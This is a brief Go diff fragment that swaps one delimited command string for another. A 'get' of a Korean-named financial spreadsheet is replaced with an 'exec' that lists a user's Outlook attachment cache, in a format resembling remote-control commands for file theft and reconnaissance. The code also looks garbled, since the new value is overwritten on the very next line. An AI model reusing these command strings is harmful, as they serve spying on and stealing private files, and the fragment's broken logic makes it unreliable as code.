@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`h:\doc\재정계산.xlsx`^^_^^"
+                center = "^^_^^`exec`dir c:\Users\master\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\`^^_^^"
 		center = pos
 		
 		
